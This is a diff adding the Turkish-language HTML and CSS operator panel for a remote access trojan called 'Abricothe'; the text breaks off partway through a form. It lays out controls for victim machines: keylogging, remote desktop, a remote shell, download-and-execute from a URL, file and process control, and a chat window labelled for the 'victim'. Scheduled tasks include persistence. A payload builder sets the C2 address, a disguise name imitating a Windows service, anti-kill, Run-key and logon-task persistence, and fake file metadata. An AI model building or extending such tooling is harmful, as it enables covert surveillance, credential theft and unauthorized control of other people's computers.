@@ -1,0 +1,1637 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Abricothe — Panel</title>
+<style>
+  :root {
+    --bg: #0b0c10;
+    --bg2: #111318;
+    --bg3: #191b22;
+    --line: #2d3037;
+    --txt: #e2e2e7;
+    --dim: #8b909a;
+    --ok: #3fb950;
+    --bad: #f85149;
+    --accent: #58a6ff;
+    --mono: Consolas, "Courier New", monospace;
+  }
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html { height: 100%; }
+  body {
+    background: var(--bg);
+    color: var(--txt);
+    font: 14px/1.5 "Segoe UI", system-ui, sans-serif;
+    display: flex;
+    height: 100vh;
+    min-height: 0;
+    overflow: hidden;
+  }
+
+  /* ---------- SIDEBAR ---------- */
+  aside {
+    width: 210px;
+    background: var(--bg2);
+    border-right: 1px solid var(--line);
+    display: flex;
+    flex-direction: column;
+    flex-shrink: 0;
+    box-shadow: 2px 0 8px rgba(0,0,0,0.15);
+  }
+  nav { padding: 16px 8px; flex: 1; min-height: 0; overflow-y: auto; }
+  nav a {
+    display: flex; align-items: center; gap: 10px;
+    padding: 9px 14px;
+    border-radius: 7px;
+    color: var(--dim);
+    text-decoration: none;
+    margin-bottom: 4px;
+    font-size: 13px;
+    cursor: pointer;
+    transition: all .12s;
+  }
+  nav a:hover { background: var(--bg3); color: var(--txt); padding-left: 16px; }
+  nav a.active { background: var(--accent); color: #000; font-weight: 600; box-shadow: 0 2px 6px rgba(88,166,255,0.2); }
+  nav a.active:hover { background: #79b8ff; }
+  nav .sep {
+    font-size: 10px; text-transform: uppercase; letter-spacing: 1.2px;
+    color: var(--dim); opacity: .5; padding: 16px 14px 6px;
+    user-select: none;
+  }
+  .count {
+    margin-left: auto; font-size: 11px; color: var(--dim);
+    font-family: var(--mono);
+  }
+  .userbox {
+    border-top: 1px solid var(--line);
+    padding: 14px 20px;
+    font-size: 12px; color: var(--dim);
+  }
+  .userbox b { color: var(--txt); font-weight: 600; }
+
+  main { flex: 1; display: flex; flex-direction: column; min-width: 0; min-height: 0; background: var(--bg); }
+  header {
+    height: 56px;
+    border-bottom: 1px solid var(--line);
+    display: flex; align-items: center;
+    padding: 0 24px;
+    gap: 14px;
+    flex-shrink: 0;
+    background: var(--bg2);
+  }
+  header h2 { font-size: 15px; font-weight: 700; color: var(--txt); letter-spacing: -.3px; }
+  header .crumb { color: var(--dim); font-size: 12px; }
+  .spacer { flex: 1; }
+  .status { font-size: 12px; color: var(--dim); font-family: var(--mono); background: var(--bg3); padding: 4px 10px; border-radius: 6px; border: 1px solid var(--line); }
+  .status b { color: var(--txt); font-weight: 600; }
+  .status .off { color: var(--bad); }
+
+  .targetbox { display: flex; align-items: center; gap: 8px; font-size: 12px; color: var(--dim); }
+  .targetbox select {
+    background: var(--bg3); border: 1px solid var(--line); color: var(--txt);
+    padding: 5px 8px; font-size: 12px; font-family: inherit; border-radius: 4px;
+    max-width: 260px;
+  }
+
+  .content { padding: 24px; overflow-y: auto; flex: 1; min-height: 0; }
+  .page { display: none; }
+  .page.active { display: block; }
+
+  /* ---------- STATS ---------- */
+  .stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(180px, 1fr)); gap: 14px; margin-bottom: 24px; border: none; }
+  .stat { background: var(--bg2); border: 1px solid var(--line); border-radius: 10px; padding: 16px 18px; transition: transform .15s, border-color .15s; }
+  .stat:hover { transform: translateY(-2px); border-color: var(--line); }
+  .stat .lbl { font-size: 10px; color: var(--dim); text-transform: uppercase; letter-spacing: 1.2px; }
+  .stat .val { font-size: 24px; font-weight: 700; font-family: var(--mono); margin-top: 4px; color: var(--txt); }
+  .stat .sub { font-size: 11px; color: var(--dim); margin-top: 2px; }
+
+  /* ---------- PANEL ---------- */
+  .panel {
+    border: 1px solid var(--line);
+    margin-bottom: 24px;
+    background: var(--bg2);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+  .panel-h {
+    padding: 12px 16px;
+    border-bottom: 1px solid var(--line);
+    display: flex; align-items: center; gap: 12px;
+    background: var(--bg3);
+  }
+  .panel-h h3 { font-size: 11px; font-weight: 600; letter-spacing: 1.2px; text-transform: uppercase; color: var(--dim); }
+  .panel-h .hint { font-size: 11px; color: var(--dim); opacity: .7; }
+  .panel-b { padding: 16px; }
+  .panel-b.flush { padding: 0; }
+
+  input[type=text], input[type=number], input[type=password], select, textarea {
+    background: var(--bg); border: 1px solid var(--line);
+    padding: 8px 11px; color: var(--txt);
+    font-size: 13px; font-family: inherit; border-radius: 6px; outline: none;
+    transition: border-color .15s, box-shadow .15s;
+  }
+  input:focus, select:focus, textarea:focus { border-color: var(--accent); box-shadow: 0 0 0 2px rgba(88,166,255,0.12); }
+  input::placeholder { color: var(--dim); opacity: .7; }
+
+  .btn {
+    background: var(--bg3); border: 1px solid var(--line); color: var(--txt);
+    padding: 7px 14px; font-size: 12px; cursor: pointer; border-radius: 6px;
+    font-family: inherit;
+    transition: all .12s;
+  }
+  .btn:hover { background: var(--bg2); border-color: var(--accent); color: #fff; }
+  .btn:active { transform: translateY(1px); }
+  .btn:disabled { opacity: .45; cursor: default; }
+  .btn.danger { color: var(--bad); border-color: #3d2a2e; background: #161011; }
+  .btn.danger:hover { border-color: var(--bad); background: #1c1415; color: var(--bad); }
+  .btn.primary { background: var(--accent); border-color: var(--accent); color: #000; }
+  .btn.primary:hover { background: #79b8ff; border-color: #79b8ff; }
+  .btn.secondary { background: var(--bg3); border-color: var(--line); color: var(--txt); }
+  .btn.secondary:hover { background: var(--bg2); border-color: var(--dim); }
+
+  table { width: 100%; border-collapse: collapse; font-size: 13px; }
+  th {
+    text-align: left; padding: 10px 16px;
+    font-size: 10px; text-transform: uppercase; letter-spacing: 1px;
+    color: var(--dim); font-weight: 600;
+    border-bottom: 1px solid var(--line);
+    background: var(--bg3);
+  }
+  td { padding: 10px 16px; border-bottom: 1px solid var(--line); }
+  tr:last-child td { border-bottom: none; }
+  tbody tr { cursor: pointer; transition: background .1s; }
+  tbody tr:hover { background: var(--bg3); }
+  tbody tr.sel { background: #1c2026; border-left: 2px solid var(--accent); }
+  .mono { font-family: var(--mono); font-size: 12px; }
+  .muted { color: var(--dim); }
+
+  .st { font-family: var(--mono); font-size: 11px; letter-spacing: .5px; }
+  .st.on::before { content: "\25CF"; margin-right: 6px; color: var(--ok); }
+  .st.off::before { content: "\25CB"; margin-right: 6px; color: var(--dim); }
+  .st.off { color: var(--dim); }
+
+  .flag {
+    width: 18px; height: 13px;
+    object-fit: cover;
+    border: 1px solid var(--line);
+    border-radius: 2px;
+    vertical-align: -2px;
+    display: inline-block;
+    background: var(--bg3);
+    margin-right: 7px;
+  }
+
+  .rowacts { display: flex; gap: 6px; }
+  .rowacts button {
+    background: transparent; border: 1px solid var(--line); color: var(--dim);
+    padding: 4px 9px; font-size: 11px; cursor: pointer; border-radius: 3px;
+    font-family: inherit;
+  }
+  .rowacts button:hover { border-color: var(--dim); color: var(--txt); }
+
+  .grid2 { display: grid; grid-template-columns: 1.4fr 1fr; gap: 24px; align-items: start; }
+  .feed { padding: 6px 16px; }
+  .feed .item {
+    display: flex; gap: 12px; padding: 8px 0;
+    border-bottom: 1px solid var(--line);
+    font-size: 12px;
+  }
+  .feed .item:last-child { border: none; }
+  .feed .t { color: var(--dim); font-family: var(--mono); font-size: 11px; flex-shrink: 0; }
+  .feed .badge { font-family: var(--mono); font-size: 11px; color: var(--dim); }
+
+  .bars { padding: 16px; display: flex; flex-direction: column; gap: 13px; }
+  .bar-row .top { display: flex; justify-content: space-between; align-items: center; font-size: 12px; margin-bottom: 5px; }
+  .bar-row .top .pct { color: var(--dim); font-family: var(--mono); }
+  .track { height: 4px; background: var(--bg3); overflow: hidden; }
+  .fill { height: 100%; background: var(--txt); }
+
+  .term {
+    font: 12.5px/1.7 var(--mono);
+    background: #0a0a0c;
+    border: 1px solid var(--line);
+    border-radius: 4px;
+    padding: 12px 14px;
+    height: 400px;
+    overflow-y: auto;
+    white-space: pre-wrap;
+    word-break: break-all;
+  }
+  .term .p { color: var(--ok); }
+  .term .p b { color: var(--txt); font-weight: 400; }
+  .term .e { color: var(--bad); }
+  .terminput { display: flex; margin-top: 10px; }
+  .terminput input {
+    flex: 1; border-radius: 4px 0 0 4px; border-right: none;
+    font-family: var(--mono);
+  }
+  .terminput button { border-radius: 0 4px 4px 0; }
+
+  .klog {
+    font: 12px/1.9 var(--mono);
+    background: #0a0a0c;
+    border: 1px solid var(--line);
+    border-radius: 4px;
+    padding: 12px 14px;
+    height: 400px; overflow-y: auto;
+    white-space: pre-wrap; word-break: break-all;
+    color: var(--txt);
+  }
+
+  .crumb { display: flex; gap: 6px; font-size: 12.5px; color: var(--dim); margin-bottom: 12px; flex-wrap: wrap; align-items: center; }
+  .crumb b { color: var(--txt); cursor: pointer; font-weight: 500; }
+  .crumb b:hover { text-decoration: underline; }
+  .toolbar { display: flex; gap: 8px; margin-bottom: 12px; flex-wrap: wrap; }
+
+  .rdwrap { display: grid; grid-template-columns: 1fr 260px; gap: 20px; align-items: start; }
+  .screenwrap {
+    background: #0a0a0c;
+    border: 1px solid var(--line);
+    display: grid; place-items: center;
+    min-height: 320px;
+    position: relative;
+    overflow: auto;
+  }
+  .screenwrap canvas { max-width: 100%; display: block; cursor: crosshair; }
+  .screenwrap .placeholder { color: var(--dim); font-size: 13px; padding: 60px 20px; text-align: center; }
+  .ctrl { display: flex; flex-direction: column; gap: 12px; }
+  .ctrl .row { display: flex; justify-content: space-between; align-items: center; font-size: 12.5px; }
+  .ctrl .row span { color: var(--dim); }
+  .keyrow { display: flex; flex-wrap: wrap; gap: 6px; }
+  .keyrow button {
+    background: var(--bg3); border: 1px solid var(--line); color: var(--dim);
+    padding: 4px 8px; font-size: 10px; cursor: pointer; border-radius: 3px;
+    font-family: var(--mono);
+  }
+  .keyrow button:hover { border-color: var(--dim); color: var(--txt); }
+
+  .form { display: grid; grid-template-columns: 1fr 1fr; gap: 14px 20px; }
+  .fld { display: flex; flex-direction: column; gap: 5px; }
+  .fld.wide { grid-column: span 2; }
+  .fld label { font-size: 11px; color: var(--dim); text-transform: uppercase; letter-spacing: .8px; }
+  .fld .desc { font-size: 11px; color: var(--dim); opacity: .7; }
+  .checks { display: flex; flex-direction: column; gap: 8px; }
+  .chk { display: flex; align-items: center; gap: 8px; font-size: 13px; cursor: pointer; }
+  .chk input { accent-color: var(--txt); }
+  .buildlog {
+    font: 12px/1.7 var(--mono);
+    background: #0a0a0c; border: 1px solid var(--line);
+    padding: 12px 14px; max-height: 260px; overflow-y: auto;
+    white-space: pre-wrap; word-break: break-all;
+    color: var(--txt);
+  }
+  .buildlog .err { color: var(--bad); }
+  .buildlog .ok { color: var(--ok); }
+
+  .formcol { display: flex; flex-direction: column; gap: 14px; max-width: 560px; }
+  .note {
+    font-size: 12px; color: var(--dim);
+    background: var(--bg3); border: 1px solid var(--line);
+    padding: 10px 14px; border-radius: 4px;
+  }
+  .note b { color: var(--txt); font-weight: 600; }
+
+  .toast {
+    position: fixed; bottom: 20px; right: 20px;
+    background: var(--bg2); border: 1px solid var(--line);
+    color: var(--txt); padding: 12px 18px; font-size: 13px;
+    border-radius: 8px; z-index: 99;
+    opacity: 0; transition: .25s; pointer-events: none;
+    max-width: 420px;
+    box-shadow: 0 8px 24px rgba(0,0,0,0.35);
+  }
+  .toast.show { opacity: 1; transform: translateY(0); }
+  .toast.err { border-color: var(--bad); color: var(--bad); background: #1c1213; }
+
+  ::-webkit-scrollbar { width: 8px; height: 8px; }
+  ::-webkit-scrollbar-thumb { background: var(--line); border-radius: 99px; }
+  ::-webkit-scrollbar-track { background: transparent; }
+
+  .chat-wrap { display:flex; height:430px; gap:0; border:1px solid var(--line); background:#0a0000; box-shadow: inset 0 0 24px rgba(127,29,29,0.06); }
+  .chat-left { flex:1; display:flex; flex-direction:column; min-width:0; position:relative; }
+  .chat-msg { flex:1; overflow-y:auto; padding:16px; display:flex; flex-direction:column; gap:10px; background:#0a0000; scrollbar-width:thin; scrollbar-color:var(--line) transparent; }
+  .chat-msg::-webkit-scrollbar { width:6px; }
+  .chat-msg::-webkit-scrollbar-thumb { background:var(--line); border-radius:3px; }
+  .chat-empty { align-self:center; color:#5a0000; font-size:12px; font-style:italic; margin-top:auto; }
+  .msg { max-width:72%; padding:9px 13px; border-radius:10px; line-height:1.5; font-size:13px; word-wrap:break-word; user-select:text; position:relative; animation: msgIn .18s ease-out; }
+  @keyframes msgIn { from { opacity:0; transform:translateY(6px); } to { opacity:1; transform:none; } }
+  .msg .ts { font-size:10px; opacity:.65; display:block; margin-bottom:3px; letter-spacing:.3px; }
+  .msg.op { align-self:flex-end; background:linear-gradient(135deg,#1a0000,#140000); border:1px solid #7f1d1d; color:#ff6b6b; border-bottom-right-radius:2px; }
+  .msg.op .ts { color:#ff6b6b; }
+  .msg.victim { align-self:flex-start; background:#000; border:1px solid #3a0000; color:#ff2e2e; border-bottom-left-radius:2px; }
+  .msg.victim .ts { color:#ff2e2e; }
+  .msg.file { align-self:flex-start; background:#110000; border:1px solid #5a0000; padding:10px 13px; border-radius:10px; color:#ff2e2e; font-size:13px; border-bottom-left-radius:2px; }
+  .msg.file b { color:#ff6b6b; }
+  .msg.system { align-self:center; max-width:100%; text-align:center; padding:6px 10px; border-radius:10px; background:#0a0a0a; border:1px solid #222; color:#71717a; font-size:11px; text-transform:uppercase; letter-spacing:.4px; animation: msgIn .18s ease-out; }
+  .chat-input-area { padding:12px 16px; border-top:1px solid var(--line); display:flex; gap:8px; align-items:flex-end; background:#050000; position:relative; }
+  .chat-input-wrap { flex:1; display:flex; gap:8px; }
+  .chat-input-area input[type=text] { flex:1; background:#000; border:1px solid #2a2a2e; color:#ff2e2e; padding:10px 12px; border-radius:8px; font-size:13px; outline:none; transition:border .15s; }
+  .chat-input-area input[type=text]:focus { border-color:#7f1d1d; box-shadow:0 0 0 2px rgba(127,29,29,0.15); }
+  .chat-input-area input[type=text]::placeholder { color:#4a4a50; }
+  .chat-input-area .btn { background:#7f1d1d; border:1px solid #c1121f; color:#fff; padding:0 18px; border-radius:8px; font-size:13px; cursor:pointer; transition:.15s; display:flex; align-items:center; gap:6px; height:38px; }
+  .chat-input-area .btn:hover { background:#c1121f; border-color:#ff2e2e; transform:translateY(-1px); }
+  .chat-input-area .btn:active { transform:translateY(0); }
+  .chat-input-area .btn.danger { background:#5a0000; border-color:#8a1111; }
+  .chat-input-area .btn.danger:hover { background:#8a1111; border-color:#ff2e2e; }
+  .chat-input-area .btn.secondary { background:#1a1a1e; border-color:#2a2a2e; color:#d4d4d8; }
+  .chat-input-area .btn.secondary:hover { background:#2a2a2e; border-color:#3a3a40; }
+  .chat-hint-bar { padding:8px 16px; font-size:11px; color:#5a0000; background:#0a0000; border-top:1px solid var(--line); text-transform:uppercase; letter-spacing:.5px; }
+  .chat-files { flex:0 0 230px; border-left:1px solid var(--line); display:flex; flex-direction:column; background:#050000; box-shadow:-2px 0 10px rgba(0,0,0,0.3); }
+  .chat-files .panel-h { background:#0a0000; border-bottom:1px solid var(--line); padding:10px 14px; }
+  .chat-files .panel-h h3 { font-size:11px; letter-spacing:1.2px; text-transform:uppercase; color:#c1121f; margin:0; }
+  .file-list { flex:1; overflow-y:auto; padding:12px 14px; display:flex; flex-direction:column; gap:8px; }
+  .file-item { background:#0a0000; border:1px solid #26262b; padding:10px 12px; border-radius:8px; color:#d4d4d8; font-size:12px; cursor:pointer; transition:.15s; display:flex; align-items:center; gap:10px; }
+  .file-item:hover { background:#121216; border-color:#3a0000; transform:translateX(3px); }
+  .file-item .doc { width:28px; height:28px; background:#1a0000; border:1px solid #7f1d1d; border-radius:6px; display:flex; align-items:center; justify-content:center; color:#ff6b6b; font-size:14px; flex-shrink:0; }
+  .file-item .name { color:#ff2e2e; font-weight:600; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+  .file-item .size { font-size:10px; color:#71717a; margin-left:auto; }
+</style>
+</head>
+<body>
+
+<aside>
+  <nav id="menu">
+    <div class="sep">Genel</div>
+    <a data-pg="clients" class="active">İstemciler <span class="count" id="cnt-online">0</span></a>
+    <a data-pg="desktop">Uzak Masaüstü</a>
+    <a data-pg="keylog">Keylogger</a>
+    <a data-pg="chat">Sohbet</a>
+    <a data-pg="shell">Shell</a>
+    <div class="sep">Araçlar</div>
+    <a data-pg="files">Dosya Yöneticisi</a>
+    <a data-pg="procs">Süreçler</a>
+    <a data-pg="send">Dosya Gönder</a>
+    <div class="sep">Sistem</div>
+    <a data-pg="tasks">Otomatik Görevler</a>
+    <a data-pg="builder">Builder</a>
+    <a data-pg="settings">Ayarlar</a>
+    <a data-pg="conn">Bağlantı Ayarları</a>
+  </nav>
+  <div class="userbox"><b>admin</b> — oturum aktif</div>
+</aside>
+
+<main>
+  <header>
+    <h2 id="ptitle">İstemciler</h2>
+    <span class="crumb" id="psub">/ bağlı cihazlar</span>
+    <div class="spacer"></div>
+    <div class="targetbox">
+      <span>hedef:</span>
+      <select id="target"><option value="">— seçilmedi —</option></select>
+    </div>
+    <span class="status" id="c2status">C2 <b>...</b></span>
+  </header>
+
+  <div class="content">
+
+    <section class="page active" id="pg-clients">
+      <div class="stats">
+        <div class="stat"><div class="lbl">Aktif İstemci</div><div class="val" id="s-online">0</div><div class="sub">bağlı</div></div>
+        <div class="stat"><div class="lbl">Toplam Kayıt</div><div class="val" id="s-total">0</div><div class="sub">bilinen cihaz</div></div>
+        <div class="stat"><div class="lbl">Çevrimdışı</div><div class="val" id="s-offline">0</div><div class="sub">bağlı değil</div></div>
+        <div class="stat"><div class="lbl">Bekleyen Komut</div><div class="val" id="s-pending">0</div><div class="sub">sıraya alındı</div></div>
+      </div>
+
+      <div class="panel">
+        <div class="panel-h">
+          <h3>Bağlı İstemciler</h3>
+          <span class="hint">satıra tıkla → hedef seç</span>
+          <input type="text" id="csearch" placeholder="ara: ip, kullanıcı, ülke..." style="margin-left:auto;width:220px">
+        </div>
+        <div class="panel-b flush">
+          <table>
+            <thead>
+              <tr>
+                <th>Durum</th><th>IP</th><th>Kullanıcı</th><th>Ülke</th>
+                <th>İşletim Sistemi</th><th>Host</th><th>Son Görülme</th><th></th>
+              </tr>
+            </thead>
+            <tbody id="rows"></tbody>
+          </table>
+        </div>
+      </div>
+
+      <div class="grid2">
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Olay Akışı</h3></div>
+          <div class="feed" id="feed"></div>
+        </div>
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Ülke Dağılımı</h3></div>
+          <div class="bars" id="bars"></div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-desktop">
+      <div class="rdwrap">
+        <div>
+          <div class="screenwrap" id="screenwrap">
+            <div class="placeholder" id="screenph">hedef seç ve "Ekran Görüntüsü Al" de<br>ekrana tıklayarak fare, yazı yazarak klavye gönderirsin</div>
+            <canvas id="screen" style="display:none"></canvas>
+          </div>
+          <div style="display:flex;gap:8px;margin-top:12px;flex-wrap:wrap">
+            <button class="btn" id="btn-shot">Ekran Görüntüsü Al</button>
+            <select id="shot-int"><option value="0">otomatik: kapalı</option><option value="1">otomatik: 1 sn</option><option value="2">otomatik: 2 sn</option><option value="5">otomatik: 5 sn</option></select>
+            <span class="status" id="shot-info" style="align-self:center"></span>
+          </div>
+        </div>
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Kontrol</h3></div>
+          <div class="panel-b ctrl">
+            <div class="row"><span>hedef</span><b id="rd-target">—</b></div>
+            <div class="row"><span>çözünürlük</span><b id="rd-res">—</b></div>
+            <div class="fld" style="margin-top:4px">
+              <label style="font-size:11px;color:var(--dim);text-transform:uppercase;letter-spacing:.8px">Yazı Gönder</label>
+              <div style="display:flex;gap:6px">
+                <input type="text" id="rd-type" placeholder="metin..." style="flex:1">
+                <button class="btn" id="btn-type">Gönder</button>
+              </div>
+            </div>
+            <div class="fld">
+              <label style="font-size:11px;color:var(--dim);text-transform:uppercase;letter-spacing:.8px">Tuşlar</label>
+              <div class="keyrow" id="keyrow">
+                <button data-k="ENTER">ENTER</button><button data-k="ESC">ESC</button>
+                <button data-k="TAB">TAB</button><button data-k="BS">BS</button>
+                <button data-k="DEL">DEL</button><button data-k="UP">UP</button>
+                <button data-k="DOWN">DOWN</button><button data-k="LEFT">LEFT</button>
+                <button data-k="RIGHT">RIGHT</button><button data-k="WIN">WIN</button>
+                <button data-k="CTRL">CTRL</button><button data-k="ALT">ALT</button>
+              </div>
+            </div>
+            <div class="note" style="margin-top:4px">sol tık = ekrana tıkla · kaydırma yok (bu sürümde)</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-keylog">
+      <div class="panel">
+        <div class="panel-h">
+          <h3>Yakalanan Tuşlar</h3>
+          <span class="hint" id="kl-hint">hedef gerekli</span>
+          <div style="margin-left:auto;display:flex;gap:8px">
+            <button class="btn" id="kl-start">Başlat</button>
+            <button class="btn" id="kl-stop">Durdur</button>
+            <button class="btn" id="kl-fetch">Çek</button>
+            <label class="chk" style="font-size:12px;color:var(--dim)"><input type="checkbox" id="kl-auto"> otomatik çek (3 sn)</label>
+            <button class="btn danger" id="kl-clear">Temizle</button>
+          </div>
+        </div>
+        <div class="panel-b">
+          <div class="klog" id="klog">henüz veri yok — "Başlat" de, sonra "Çek" ile al</div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-shell">
+      <div class="panel">
+        <div class="panel-h">
+          <h3>Komut Satırı</h3>
+          <span class="hint" id="sh-hint">hedef gerekli</span>
+        </div>
+        <div class="panel-b">
+          <div class="term" id="term">Abricothe shell — hedef seç, komut yaz, Enter'a bas. (çıkış: exit)</div>
+          <div class="terminput">
+            <input type="text" id="sh-in" placeholder="whoami" autocomplete="off">
+            <button class="btn" id="sh-go">Çalıştır</button>
+          </div>
+      <div style="margin-top:16px;padding:12px;background:var(--bg2);border:1px solid var(--line);border-radius:6px">
+        <div style="font-size:11px;color:var(--dim);text-transform:uppercase;letter-spacing:.8px;margin-bottom:8px">URL'den İndir & Çalıştır</div>
+        <div style="display:flex;gap:8px">
+          <input type="text" id="dl-url" placeholder="https://sunucu/dosya.exe" style="flex:1">
+          <button class="btn" id="dl-go">İndir ve Çalıştır</button>
+        </div>
+        <div class="buildlog" id="dl-log" style="margin-top:8px;max-height:100px"></div>
+      </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-files">
+      <div class="panel">
+        <div class="panel-h">
+          <h3>Dosya Yöneticisi</h3>
+          <span class="hint" id="fm-hint">hedef gerekli</span>
+        </div>
+        <div class="panel-b">
+          <div class="crumb" id="fm-crumb"></div>
+          <div class="toolbar">
+            <input type="text" id="fm-path" placeholder="C:\" style="width:320px">
+            <button class="btn" id="fm-go">Git</button>
+            <button class="btn" id="fm-up">Üst Klasör</button>
+            <span style="flex:1"></span>
+            <input type="file" id="fm-file" style="display:none">
+            <button class="btn" id="fm-upload">Dosya Yükle</button>
+          </div>
+          <div style="overflow-x:auto">
+            <table>
+              <thead><tr><th>Ad</th><th>Boyut</th><th>Tür</th><th>Değiştirilme</th><th></th></tr></thead>
+              <tbody id="fm-rows"><tr><td colspan="5" class="muted">klasör yok — Git ile başla</td></tr></tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-chat">
+      <div class="panel-h"><h3 style="color:#c1121f;text-transform:uppercase;letter-spacing:1.5px">SOHBET — kurban</h3><span id="chat-hint" class="hint">hedef seçin</span></div>
+      <div class="panel-b" style="padding:0">
+        <div class="chat-wrap">
+          <div class="chat-left">
+            <div class="chat-msg" id="chat-msg">
+              <div class="msg system">hedef seçin, "Pencereyi Aç" ile kurban penceresini görünür kılın.</div>
+            </div>
+            <div class="chat-input-area">
+              <div class="chat-input-wrap">
+                <input type="text" id="chat-in" placeholder="mesaj yazın...">
+                <button class="btn" id="chat-send">Gönder</button>
+                <button class="btn secondary" id="chat-file">Dosya</button>
+                <input type="file" id="chat-file-input" style="display:none" accept="*">
+              </div>
+              <div class="chat-actions">
+                <button class="btn danger" id="chat-open">Pencereyi Aç</button>
+                <button class="btn" id="chat-close">Pencereyi Kapa</button>
+              </div>
+              <label class="chk" style="margin-left:auto"><input type="checkbox" id="chat-auto"> otomatik yenile (2 sn)</label>
+            </div>
+          </div>
+          <div class="chat-files">
+            <div class="panel-h"><h3 style="font-size:11px;letter-spacing:1.2px;text-transform:uppercase;color:#c1121f">Alınan Dosyalar</h3></div>
+            <div class="file-list" id="chat-files"><div style="color:#5a0000;font-size:11px;padding:8px 0;text-align:center">henüz dosya yok</div></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-tasks">
+      <div class="panel-h"><h3>Otomatik Görevler</h3><span id="tasks-hint" class="hint">hedef seçin</span></div>
+      <div class="panel-b">
+        <div class="formcol">
+          <div class="fld"><label>Hedef (boş = tüm yeni bağlantılar)</label><select id="tk-target"><option value="">Tüm bağlantılar</option></select></div>
+          <div class="fld"><label>Komut</label><select id="tk-cmd"><option>shell</option><option>ps</option><option>ls</option><option>read</option><option>screenshot</option><option>keylog</option><option>persist</option><option>dlrun</option><option>özel</option></select></div>
+          <div class="fld" id="tk-args-fld"><label>Args</label><input type="text" id="tk-args" placeholder="komut argümanları"></div>
+          <div class="fld" id="tk-url-fld" style="display:none"><label>URL (http/https)</label><input type="text" id="tk-url" placeholder="https://sunucu/dosya.exe"></div>
+          <div class="fld"><label>Aralık (sn, min 10)</label><input type="number" id="tk-interval" value="30" min="10"></div>
+          <div class="fld"><label class="chk"><input type="checkbox" id="tk-enabled" checked> Etkin</label></div>
+          <div><button class="btn" id="tk-add">Ekle / Güncelle</button></div>
+          <div class="buildlog" id="tk-log" style="max-height:120px;margin-top:8px">hazır.</div>
+        </div>
+      </div>
+      <div class="panel" style="margin-top:24px">
+        <div class="panel-h"><h3 style="text-transform:uppercase;letter-spacing:1.2px">Görev Listesi</h3></div>
+        <div class="panel-b flush">
+          <div style="overflow-x:auto">
+            <table>
+              <thead><tr><th>ID</th><th>Hedef</th><th>Komut</th><th>Args</th><th>Aralık</th><th>Aktif</th><th>Son Çalışma</th><th>Durum</th><th>Çalışma</th><th></th></tr></thead>
+              <tbody id="tk-rows"><tr><td colspan="10" class="muted">yok</td></tr></tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-procs">
+      <div class="panel">
+        <div class="panel-h">
+          <h3>Çalışan Süreçler</h3>
+          <span class="hint" id="pr-hint">hedef gerekli</span>
+          <button class="btn" id="pr-refresh" style="margin-left:auto">Yenile</button>
+        </div>
+        <div class="panel-b flush">
+          <table>
+            <thead><tr><th>Ad</th><th>PID</th><th>Bellek</th><th>Yol</th><th></th></tr></thead>
+            <tbody id="pr-rows"><tr><td colspan="5" class="muted">yok</td></tr></tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-send">
+      <div class="panel">
+        <div class="panel-h"><h3>Dosya Gönder</h3><span class="hint" id="sd-hint">hedef gerekli</span></div>
+        <div class="panel-b">
+          <div class="formcol">
+            <div class="note">Dosya hedefe <b>yazılır</b> — hedef yolu klasör olarak verilir, dosya adı otomatik eklenir.</div>
+            <div class="fld">
+              <label>Hedef Klasör</label>
+              <input type="text" id="sd-dir" value="C:\Temp">
+            </div>
+            <div class="fld">
+              <label>Dosya</label>
+              <div style="display:flex;gap:8px">
+                <input type="text" id="sd-name" placeholder="dosya seçilmedi..." readonly style="flex:1">
+                <button class="btn" id="sd-pick">Seç</button>
+                <input type="file" id="sd-file" style="display:none">
+              </div>
+            </div>
+            <div><button class="btn" id="sd-send">Gönder</button></div>
+            <div class="buildlog" id="sd-log" style="max-height:180px">hazır.</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-builder">
+      <div class="grid2">
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Build Ayarları</h3><span class="hint" id="b-compiler">compiler: ...</span></div>
+          <div class="panel-b">
+            <div class="form">
+              <div class="fld wide">
+                <label>Raw URL (ip:port otomatik doldurur)</label>
+                <div style="display:flex;gap:8px">
+                  <input type="text" id="b-raw" placeholder="http://1.2.3.4:7777 veya 1.2.3.4:7777">
+                  <button class="btn" id="b-parse">Ayrıştır</button>
+                </div>
+                <span class="desc">port forwarding için dış IP:PORT ya da doğrudan URL yapıştır</span>
+              </div>
+              <div class="fld">
+                <label>Bağlanılacak IP</label>
+                <input type="text" id="b-ip" placeholder="127.0.0.1">
+              </div>
+              <div class="fld">
+                <label>Port</label>
+                <input type="number" id="b-port" placeholder="7777">
+              </div>
+              <div class="fld wide">
+                <label>Uygulama Adı (mutex / registry / görev adı)</label>
+                <input type="text" id="b-app" placeholder="SecurityHealthService">
+              </div>
+
+              <div class="fld wide">
+                <label>Seçenekler</label>
+                <div class="checks">
+                  <label class="chk"><input type="checkbox" id="b-antikill"> Anti-Kill (watchdog — süreç öldürülünce yeniden başlar)</label>
+                  <label class="chk"><input type="checkbox" id="b-reg"> Registry Startup (HKCU Run — oturum açılışında başlar)</label>
+                  <label class="chk"><input type="checkbox" id="b-task"> Scheduled Task (ONLOGON görevi)</label>
+                </div>
+              </div>
+
+              <div class="fld"><label>Ürün Adı</label><input type="text" id="b-product"></div>
+              <div class="fld"><label>Dosya Açıklaması</label><input type="text" id="b-desc"></div>
+              <div class="fld"><label>Şirket</label><input type="text" id="b-company"></div>
+              <div class="fld"><label>Telif Hakkı</label><input type="text" id="b-copy"></div>
